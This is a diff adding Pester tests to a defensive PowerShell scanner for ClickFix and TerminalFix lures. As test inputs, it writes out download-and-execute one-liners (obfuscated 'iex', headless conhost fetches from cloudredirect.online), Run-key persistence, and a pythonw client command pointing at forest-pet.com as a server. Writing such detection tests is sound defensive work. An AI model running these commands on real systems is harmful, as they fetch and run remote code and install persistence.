@@ -522,6 +522,277 @@ Describe 'ClickFix clipboard and PowerShell history' {
 
         $script:Findings.Count | Should -Be 0
     }
+
+    It 'recognises obfuscated Invoke-Expression, custom headers and escaped URLs' {
+        $warden = "irm 'https://example.invalid/p' -Headers @{'X-WUA'='x'} -TimeoutSec 45 | &('i'+'e'+'x')"
+        $verdict = Get-ClickFixVerdict -Text $warden
+
+        $verdict.Match | Should -BeTrue
+        ($verdict.Reasons -join '; ') | Should -Match 'obfuscated Invoke-Expression'
+        ($verdict.Reasons -join '; ') | Should -Match 'custom request headers'
+
+        $msi = Get-ClickFixVerdict -Text 'msieXeC.exe /package http:\/\/example.invalid\/pkg.msi /qn'
+        $msi.Match | Should -BeTrue
+        ($msi.Reasons -join '; ') | Should -Match 'msiexec loads a remote package'
+    }
+
+    It 'recognises the TerminalFix headless conhost and Cloudflare terminal lure' {
+        $payload = @(
+            'cls;'
+            "Write-Host 'Starting Cloudflare verification...';"
+            "saps conhost -Args '--headless','powershell','-c','iwr -Uri https://cloudredirect.online/get_verify?i=78XX -OutF x.zip';"
+            "Write-Host 'I am not a robot - Cloudflare ID: d0a0418f20770f67'"
+        ) -join "`n"
+        $verdict = Get-ClickFixVerdict -Text $payload
+
+        $verdict.Match | Should -BeTrue
+        ($verdict.Reasons -join '; ') | Should -Match 'headless console'
+        ($verdict.Reasons -join '; ') | Should -Match 'Cloudflare terminal'
+
+        $chain = "iwr https://example.invalid/x.zip -OutF x.zip; Expand-Archive x.zip; attrib +h +s x; sp 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -na 'snowflake' -val 'x\bin.exe'"
+        $chainVerdict = Get-ClickFixVerdict -Text $chain
+        $chainVerdict.Match | Should -BeTrue
+        ($chainVerdict.Reasons -join '; ') | Should -Match 'hides a folder and adds a Run key'
+
+        $c2 = Get-ClickFixVerdict -Text 'pythonw.exe client.py --server forest-pet.com --port 443'
+        $c2.Match | Should -BeTrue
+        ($c2.Reasons -join '; ') | Should -Match 'TerminalFix delivery domain'
+        (Get-ClickFixVerdict -Text 'https://qurl.sh/abc').Match | Should -BeFalse
+
+        (Get-ClickFixVerdict -Text 'irm https://example.invalid/install.ps1 | iex').Match | Should -BeFalse
+    }
+
+    It 'reports a multi-line TerminalFix paste in PowerShell history as a trace' {
+        $history = Join-Path $TestDrive ('history-' + [guid]::NewGuid().ToString('N') + '.txt')
+        Set-Content -LiteralPath $history -Value @(
+            'Get-Date',
+            'cls;',
+            "saps conhost -Args '--headless',",
+            "'powershell','-c','iwr -Uri https://example.invalid/x -OutF x.zip';",
+            'attrib +h +s $($pwd)\251;',
+            'sp ''HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'' -na ''snowflake'' -val ''$($pwd)\251\bin.exe'';'
+        )
+
+        Test-PowerShellHistory -Path $history
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'PSHISTORY'
+        $script:Findings[0].Severity | Should -Be 'Low'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Target | Should -Match 'line 3'
+        $script:Findings[0].Detail | Should -Match 'multi-line paste'
+        $script:Findings[0].Detail | Should -Match 'left in place'
+        Test-Path -LiteralPath $history | Should -BeTrue
+    }
+
+    It 'reports interactive ClickFix script blocks and skips file-backed blocks' {
+        $events = @(
+            [pscustomobject]@{ ScriptBlockText = 'irm https://example.invalid/a.ps1 | iex'; Path = ''; TimeCreated = '2026-12-21 10:00:00'; MessageNumber = '1'; MessageTotal = '1' },
+            [pscustomobject]@{ ScriptBlockText = 'powershell -w hidden -c "irm https://example.invalid/b.ps1 | iex"'; Path = ''; TimeCreated = '2026-12-21 10:01:00'; MessageNumber = '1'; MessageTotal = '1' },
+            [pscustomobject]@{ ScriptBlockText = 'powershell -w hidden -c "irm https://example.invalid/c.ps1 | iex"'; Path = 'C:\Users\Test\script.ps1'; TimeCreated = '2026-12-21 10:02:00'; MessageNumber = '1'; MessageTotal = '1' },
+            [pscustomobject]@{ ScriptBlockText = '# MrBeastScamRemover-Engine-Marker powershell -w hidden -c "irm https://example.invalid/d.ps1 | iex"'; Path = ''; TimeCreated = '2026-12-21 10:03:00'; MessageNumber = '1'; MessageTotal = '1' },
+            [pscustomobject]@{ ScriptBlockText = 'Get-Date'; Path = ''; TimeCreated = '2026-12-21 10:04:00'; MessageNumber = '1'; MessageTotal = '1' }
+        )
+
+        Test-PowerShellScriptBlocks -Events $events
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'PSSCRIPTBLOCK'
+        $script:Findings[0].Severity | Should -Be 'Low'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Target | Should -Match '2026-12-21 10:01:00'
+        $script:Findings[0].Detail | Should -Match 'left in place'
+    }
+}
+
+Describe 'TerminalFix guard' {
+
+    BeforeAll {
+        function Invoke-TerminalFixGuard {
+            param([hashtable]$Splat = @{})
+
+            $parameters = @{
+                ProgramDataDir = ''
+                UserProfile    = ''
+                PublicDir      = ''
+                Tasks          = @()
+                Processes      = @()
+                RunValues      = @()
+            }
+            foreach ($key in $Splat.Keys) { $parameters[$key] = $Splat[$key] }
+            Test-TerminalFix @parameters
+        }
+    }
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:CheckName   = ''
+        $script:CheckCount  = 0
+        $script:SilentScan  = $true
+    }
+
+    It 'flags a hidden backup-vendor ProgramData folder with bin.exe as report-only High' {
+        $programData = Join-Path $TestDrive ('ProgramData-' + [guid]::NewGuid().ToString('N'))
+        $folder = Join-Path $programData 'ArcserveUDP'
+        New-Item -ItemType Directory -Path $folder -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $folder 'bin.exe') -Value 'MZ'
+        $item = Get-Item -LiteralPath $folder -Force
+        $item.Attributes = $item.Attributes -bor [IO.FileAttributes]::Hidden
+
+        Invoke-TerminalFixGuard -Splat @{ ProgramDataDir = $programData }
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'TERMINALFIX-STAGING'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Target | Should -Be $folder
+        $script:Findings[0].Evidence | Should -Match 'hidden folder'
+        $script:Findings[0].Evidence | Should -Match 'bin\.exe'
+        Test-Path -LiteralPath (Join-Path $folder 'bin.exe') | Should -BeTrue
+    }
+
+    It 'flags a hidden three-digit profile folder with bin.exe but not an ordinary folder' {
+        $profile = Join-Path $TestDrive ('profile-' + [guid]::NewGuid().ToString('N'))
+        $hidden = Join-Path $profile '251'
+        $normal = Join-Path $profile '252'
+        New-Item -ItemType Directory -Path $hidden -Force | Out-Null
+        New-Item -ItemType Directory -Path $normal -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $hidden 'bin.exe') -Value 'MZ'
+        Set-Content -LiteralPath (Join-Path $normal 'bin.exe') -Value 'MZ'
+        $item = Get-Item -LiteralPath $hidden -Force
+        $item.Attributes = $item.Attributes -bor [IO.FileAttributes]::Hidden
+
+        Invoke-TerminalFixGuard -Splat @{ UserProfile = $profile }
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'TERMINALFIX-STAGING'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Target | Should -Be $hidden
+        $script:Findings[0].Evidence | Should -Match 'hidden folder containing bin\.exe'
+    }
+
+    It 'flags the Public Python client staging folder as report-only High' {
+        $public = Join-Path $TestDrive ('Users\Public-' + [guid]::NewGuid().ToString('N'))
+        $pythonDir = Join-Path $public 'python'
+        New-Item -ItemType Directory -Path $pythonDir -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $pythonDir 'client.py') -Value 'print(1)'
+        Set-Content -LiteralPath (Join-Path $pythonDir 'pythonw.exe') -Value 'MZ'
+
+        Invoke-TerminalFixGuard -Splat @{ PublicDir = $public }
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'TERMINALFIX-PYTHON'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Target | Should -Be (Join-Path $pythonDir 'client.py')
+        $script:Findings[0].Evidence | Should -Match 'client\.py'
+    }
+
+    It 'flags autorun values pointing at TerminalFix staging paths' {
+        $values = @(
+            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'snowflake'; Value = 'C:\Users\Test\251\bin.exe' },
+            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'OneDrive'; Value = 'C:\Program Files\Microsoft OneDrive\OneDrive.exe /background' }
+        )
+
+        Invoke-TerminalFixGuard -Splat @{ RunValues = $values }
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'TERMINALFIX-RUN'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Target | Should -Match 'snowflake'
+        $script:Findings[0].Evidence | Should -Match 'three-digit profile folder'
+    }
+
+    It 'flags scheduled tasks that run from a backup-vendor ProgramData folder' {
+        $task = [pscustomobject]@{
+            TaskName = 'ArcserveUDP'; TaskPath = '\'
+            Actions  = @([pscustomobject]@{ Execute = 'C:\ProgramData\ArcserveUDP\bin.exe'; Arguments = '' })
+        }
+        $normal = [pscustomobject]@{
+            TaskName = 'NormalTask'; TaskPath = '\Vendor\'
+            Actions  = @([pscustomobject]@{ Execute = 'C:\Program Files\Vendor\app.exe'; Arguments = '--background' })
+        }
+
+        Invoke-TerminalFixGuard -Splat @{ Tasks = @($task, $normal) }
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'TERMINALFIX-TASK'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Target | Should -Be '\ArcserveUDP'
+        $script:Findings[0].Evidence | Should -Match 'backup-vendor ProgramData folder'
+    }
+
+    It 'flags processes running from staging paths or a ClickFix command line' {
+        $processes = @(
+            [pscustomobject]@{
+                Name = 'pythonw.exe'; ProcessId = 910
+                ExecutablePath = 'C:\Users\Public\python\pythonw.exe'
+                CommandLine = 'pythonw.exe client.py --server forest-pet.com --port 443 --uuid 1234'
+            },
+            [pscustomobject]@{
+                Name = 'powershell.exe'; ProcessId = 911
+                ExecutablePath = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+                CommandLine = 'powershell.exe -w hidden -c "irm https://example.invalid/a.ps1 | iex"'
+            },
+            [pscustomobject]@{
+                Name = 'notepad.exe'; ProcessId = 912
+                ExecutablePath = 'C:\Windows\System32\notepad.exe'
+                CommandLine = 'notepad.exe notes.txt'
+            }
+        )
+
+        Invoke-TerminalFixGuard -Splat @{ Processes = $processes }
+
+        $script:Findings.Count | Should -Be 2
+        @($script:Findings | Where-Object { $_.Rule -eq 'TERMINALFIX-PROCESS' }).Count | Should -Be 2
+        @($script:Findings | Where-Object { $_.Severity -eq 'High' -and -not $_.Removable }).Count | Should -Be 2
+        $script:Findings[0].Target | Should -Be 'pythonw.exe (PID 910)'
+        $script:Findings[0].Evidence | Should -Match 'Public Python staging folder'
+        $script:Findings[1].Target | Should -Be 'powershell.exe (PID 911)'
+        $script:Findings[1].Evidence | Should -Match 'ClickFix-style command line'
+    }
+
+    It 'leaves ordinary folders, Run values, tasks and processes alone' {
+        $programData = Join-Path $TestDrive ('ProgramData-' + [guid]::NewGuid().ToString('N'))
+        $folder = Join-Path $programData 'CommvaultCompleteBackup'
+        New-Item -ItemType Directory -Path $folder -Force | Out-Null
+        $profile = Join-Path $TestDrive ('profile-' + [guid]::NewGuid().ToString('N'))
+        $empty = Join-Path $profile '123'
+        New-Item -ItemType Directory -Path $empty -Force | Out-Null
+        $item = Get-Item -LiteralPath $empty -Force
+        $item.Attributes = $item.Attributes -bor [IO.FileAttributes]::Hidden
+        $public = Join-Path $TestDrive ('Users\Public-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path (Join-Path $public 'python') -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $public 'python\notes.txt') -Value 'hello'
+
+        $values = @(
+            [pscustomobject]@{ Key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'; Name = 'OneDrive'; Value = 'C:\Program Files\Microsoft OneDrive\OneDrive.exe /background' }
+        )
+        $task = [pscustomobject]@{
+            TaskName = 'NormalTask'; TaskPath = '\Vendor\'
+            Actions  = @([pscustomobject]@{ Execute = 'C:\Program Files\Vendor\app.exe'; Arguments = '--background' })
+        }
+        $process = [pscustomobject]@{
+            Name = 'notepad.exe'; ProcessId = 700; CommandLine = 'notepad.exe notes.txt'; ExecutablePath = 'C:\Windows\System32\notepad.exe'
+        }
+
+        Invoke-TerminalFixGuard -Splat @{
+            ProgramDataDir = $programData
+            UserProfile = $profile
+            PublicDir = $public
+            RunValues = $values
+            Tasks = @($task)
+            Processes = @($process)
+        }
+
+        $script:Findings.Count | Should -Be 0
+    }
 }
 
 Describe 'Editor extensions and Java sideload' {
